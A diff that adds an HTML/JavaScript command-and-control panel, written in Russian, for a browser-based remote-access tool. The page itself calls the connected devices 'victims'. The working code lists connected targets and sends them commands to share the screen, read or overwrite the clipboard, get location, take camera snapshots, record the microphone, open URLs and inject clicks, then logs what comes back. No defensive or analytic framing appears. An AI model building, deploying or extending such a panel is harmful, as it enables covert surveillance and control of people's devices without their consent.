@@ -1,0 +1,211 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>Космос · панель</title>
+<style>
+  :root{--bg:#05070f;--line:#1b2a3d;--fg:#d7e6ff;--muted:#6f86a6;
+    --accent:#5aa9ff;--accent2:#a06eff;--ok:#2ecc71;--err:#e74c3c}
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;background:var(--bg);color:var(--fg);
+    font:15px/1.4 system-ui,sans-serif;min-height:100dvh;overflow-x:hidden}
+  canvas#bg{position:fixed;inset:0;width:100%;height:100%;z-index:0}
+  .wrap{position:relative;z-index:1;padding:12px 12px 96px;max-width:920px;margin:0 auto}
+  h1{font-size:17px;font-weight:600;letter-spacing:.08em;margin:0 0 12px;
+    display:flex;align-items:center;gap:10px}
+  h1 .badge{font-size:11px;padding:3px 8px;border-radius:999px;
+    background:linear-gradient(90deg,var(--accent),var(--accent2));
+    color:#031018;font-weight:700}
+  .card{background:linear-gradient(180deg,rgba(20,30,45,.92),rgba(12,19,29,.92));
+    border:1px solid var(--line);border-radius:16px;padding:12px;margin-bottom:12px;
+    box-shadow:0 8px 30px rgba(0,0,0,.35);backdrop-filter:blur(6px)}
+  .row{display:flex;gap:8px;align-items:center;margin-bottom:8px}
+  select,input,button{font:inherit;color:var(--fg);background:#0f1826;
+    border:1px solid var(--line);border-radius:12px;padding:12px 14px;
+    outline:none;transition:.15s}
+  select:focus,input:focus{border-color:var(--accent);box-shadow:0 0 0 3px rgba(90,169,255,.15)}
+  button{min-height:48px;cursor:pointer;touch-action:manipulation}
+  button:active{transform:scale(.97)}
+  button.acc{background:linear-gradient(90deg,var(--accent),var(--accent2));
+    border:0;color:#031018;font-weight:700}
+  button.ghost{background:#0f1826}
+  .grid{display:grid;grid-template-columns:1fr 1fr;gap:8px}
+  #screen{width:100%;border-radius:12px;background:#000;aspect-ratio:16/9;
+    object-fit:contain;border:1px solid var(--line);display:block}
+  .pad{position:relative;height:160px;border-radius:18px;
+    background:radial-gradient(circle at 50% 50%,rgba(90,169,255,.10),transparent 70%),#0c1420;
+    border:1px solid var(--line);touch-action:none;overflow:hidden;margin:10px 0}
+  .pad .ring{position:absolute;inset:20%;border:1px dashed rgba(90,169,255,.25);border-radius:50%}
+  .pad .knob{position:absolute;width:58px;height:58px;border-radius:50%;
+    left:50%;top:50%;transform:translate(-50%,-50%);
+    background:linear-gradient(135deg,var(--accent),var(--accent2));
+    box-shadow:0 0 24px rgba(90,169,255,.55);transition:left .06s,top .06s}
+  #log{font:12px ui-monospace,monospace;background:#08101b;border:1px solid var(--line);
+    border-radius:12px;padding:10px;height:130px;overflow:auto;white-space:pre-wrap;
+    color:#8aa0b5}
+  #log .ok{color:var(--ok)}#log .err{color:var(--err)}
+  .bar{position:fixed;left:0;right:0;bottom:0;z-index:2;display:flex;gap:8px;
+    padding:10px 12px;background:rgba(8,13,22,.85);backdrop-filter:blur(10px);
+    border-top:1px solid var(--line)}
+  .bar button{flex:1}
+  .hint{font-size:12px;color:var(--muted);margin:4px 0 0}
+</style>
+</head>
+<body>
+<canvas id="bg"></canvas>
+<div class="wrap">
+  <h1>☄ BROK · панель <span class="badge" id="connBadge">оффлайн</span></h1>
+  <div class="card">
+    <div class="row">
+      <select id="target" style="flex:2"><option value="">— выбери цель —</option></select>
+      <button id="refresh" class="ghost" style="flex:1">↻</button>
+    </div>
+    <p class="hint">Цель появляется, когда жертва откроет страницу.</p>
+  </div>
+  <div class="card">
+    <button id="share" class="acc" style="width:100%;min-height:56px">📱 Показать экран</button>
+    <video id="screen" autoplay muted playsinline style="margin-top:10px"></video>
+  </div>
+  <div class="card">
+    <div class="pad" id="pad"><div class="ring"></div><div class="knob" id="knob"></div></div>
+    <div class="grid">
+      <button id="tapclick" class="ghost">🖱 Клик</button>
+      <button id="tapwheel" class="ghost">⤒ Скролл</button>
+    </div>
+  </div>
+  <div class="card">
+    <div class="grid">
+      <button data-op="fullscreen" class="ghost">Fullscreen</button>
+      <button data-op="vibrate" class="ghost">Vibrate</button>
+      <button data-op="clipboard_read" class="ghost">Read clip</button>
+      <button data-op="battery" class="ghost">Battery</button>
+      <button data-op="location" class="ghost">Location</button>
+      <button data-op="camera_snap" class="ghost">Camera</button>
+      <button data-op="mic_rec" class="ghost">Mic 3s</button>
+      <button data-op="notify" class="ghost">Notify</button>
+    </div>
+  </div>
+  <div class="card">
+    <div class="row"><input id="url" placeholder="https://…" style="flex:2">
+      <button id="openurl" class="acc">Открыть</button></div>
+    <div class="row"><input id="clipt" placeholder="текст в буфер" style="flex:2">
+      <button id="setclip" class="ghost">📋</button></div>
+  </div>
+  <div class="card"><div id="log"></div></div>
+</div>
+<div class="bar">
+  <button id="reconnect" class="acc">Reconnect</button>
+  <button id="clear" class="ghost">Clear log</button>
+</div>
+<script>
+const cvs=document.getElementById('bg'),ctx=cvs.getContext('2d');
+let W,H,stars=[];
+function resize(){
+  W=cvs.width=innerWidth*devicePixelRatio;H=cvs.height=innerHeight*devicePixelRatio;
+  cvs.style.width=innerWidth+'px';cvs.style.height=innerHeight+'px';
+  const n=Math.min(220,Math.floor((innerWidth*innerHeight)/9000));
+  stars=Array.from({length:n},()=>({x:Math.random()*W,y:Math.random()*H,
+    z:Math.random()*.8+.2,r:Math.random()*1.4+.3,hue:200+Math.random()*80,
+    tw:Math.random()*Math.PI*2}));
+}
+addEventListener('resize',resize);resize();
+let t0=performance.now();
+function frame(now){
+  const dt=Math.min(.05,(now-t0)/1000);t0=now;
+  ctx.fillStyle='rgba(5,7,15,.6)';ctx.fillRect(0,0,W,H);
+  for(const s of stars){
+    s.tw+=dt*(.8+s.z);const a=.4+.6*Math.abs(Math.sin(s.tw));
+    ctx.beginPath();ctx.fillStyle=`hsla(${s.hue},80%,80%,${a})`;
+    ctx.shadowBlur=5*s.z;ctx.shadowColor=`hsla(${s.hue},90%,70%,${a*.5})`;
+    ctx.arc(s.x,s.y,s.r*s.z,0,Math.PI*2);ctx.fill();
+  }
+  ctx.shadowBlur=0;requestAnimationFrame(frame);
+}
+requestAnimationFrame(frame);
+
+const WS_URL=location.origin.replace(/^http/,'ws');
+const $=s=>document.querySelector(s);
+const badge=$('#connBadge');
+let ws,targetId=null,pc=null;
+function log(msg,cls=''){
+  const l=$('#log');const d=document.createElement('div');
+  d.className=cls;d.textContent=msg;l.appendChild(d);l.scrollTop=l.scrollHeight;
+}
+function connect(){
+  ws=new WebSocket(WS_URL);
+  ws.onopen=()=>{badge.textContent='онлайн';badge.style.background='var(--ok)';
+    ws.send(JSON.stringify({type:'hello',role:'panel'}));log('WS открыт','ok')};
+  ws.onclose=()=>{badge.textContent='оффлайн';badge.style.background='var(--err)';
+    log('WS закрыт','err');setTimeout(connect,2000)};
+  ws.onmessage=async e=>{
+    const m=JSON.parse(e.data);
+    if(m.type==='clients'){
+      const sel=$('#target'),cur=sel.value;
+      sel.innerHTML='<option value="">— выбери цель —</option>'+
+        m.list.map(c=>`<option value="${c.id}">${c.id.slice(0,8)} ${c.ua||''}</option>`).join('');
+      if([...sel.options].some(o=>o.value===cur))sel.value=cur;return;
+    }
+    if(m.from&&m.type==='offer'){
+      if(!pc){
+        pc=new RTCPeerConnection({iceServers:[{urls:'stun:stun.l.google.com:19302'}]});
+        pc.ontrack=ev=>{$('#screen').srcObject=ev.streams[0]};
+        pc.onicecandidate=ev=>ev.candidate&&send({type:'ice',cand:ev.candidate});
+      }
+      await pc.setRemoteDescription(m.sdp);
+      const ans=await pc.createAnswer();
+      await pc.setLocalDescription(ans);
+      send({type:'answer',sdp:ans});return;
+    }
+    if(m.from&&m.type==='answer'){await pc?.setRemoteDescription(m.sdp);return}
+    if(m.from&&m.type==='ice'){await pc?.addIceCandidate(m.cand).catch(()=>{});return}
+    if(m.from&&m.type==='result'){
+      log(`${m.op} → ${m.ok?'ok':'ERR: '+m.error}${m.data?' · '+JSON.stringify(m.data).slice(0,120):''}`,
+        m.ok?'ok':'err');
+    }
+  };
+}
+connect();
+function send(payload){
+  if(!ws||ws.readyState!==1||!targetId)return;
+  ws.send(JSON.stringify({type:'relay',to:targetId,payload}));
+}
+function cmd(op,args){send({type:'cmd',op,args})}
+$('#target').onchange=e=>{targetId=e.target.value||null;log('цель: '+targetId)};
+$('#refresh').onclick=()=>ws?.send(JSON.stringify({type:'list'}));
+$('#reconnect').onclick=()=>ws?.close();
+$('#clear').onclick=()=>{$('#log').textContent=''};
+$('#share').onclick=()=>{if(!targetId)return log('сначала выбери цель','err');cmd('share_screen')};
+document.querySelectorAll('[data-op]').forEach(b=>b.onclick=()=>cmd(b.dataset.op));
+$('#openurl').onclick=()=>cmd('open_url',{url:$('#url').value});
+$('#setclip').onclick=()=>cmd('clipboard_write',{text:$('#clipt').value});
+
+const pad=$('#pad'),knob=$('#knob');
+let padActive=false,lastX=0,lastY=0,moved=0;
+function point(e){
+  const r=pad.getBoundingClientRect();const t=e.touches?.[0]??e;
+  return {x:(t.clientX-r.left)/r.width,y:(t.clientY-r.top)/r.height};
+}
+pad.addEventListener('touchstart',e=>{padActive=true;moved=0;
+  const p=point(e);lastX=p.x;lastY=p.y},{passive:true});
+pad.addEventListener('touchmove',e=>{
+  if(!padActive)return;const p=point(e);
+  const dx=p.x-lastX,dy=p.y-lastY;lastX=p.x;lastY=p.y;
+  moved+=Math.abs(dx)+Math.abs(dy);
+  knob.style.left=(50+Math.max(-42,Math.min(42,(p.x-.5)*160)))+'%';
+  knob.style.top=(50+Math.max(-42,Math.min(42,(p.y-.5)*160)))+'%';
+  if(Math.abs(dy)>.02)send({type:'cmd',op:'pad_wheel',args:{dy:-dy*600}});
+  e.preventDefault();
+},{passive:false});
+pad.addEventListener('touchend',e=>{
+  padActive=false;knob.style.left='50%';knob.style.top='50%';
+  if(moved<.02){
+    const r=pad.getBoundingClientRect();const t=e.changedTouches?.[0]??e;
+    cmd('pad_click',{x:(t.clientX-r.left)/r.width*innerWidth,
+      y:(t.clientY-r.top)/r.height*innerHeight});
+  }
+});
+$('#tapclick').onclick=()=>cmd('pad_click',{x:innerWidth/2,y:innerHeight/2});
+$('#tapwheel').onclick=()=>cmd('pad_wheel',{dy:120});
+</script>
+</body></html>
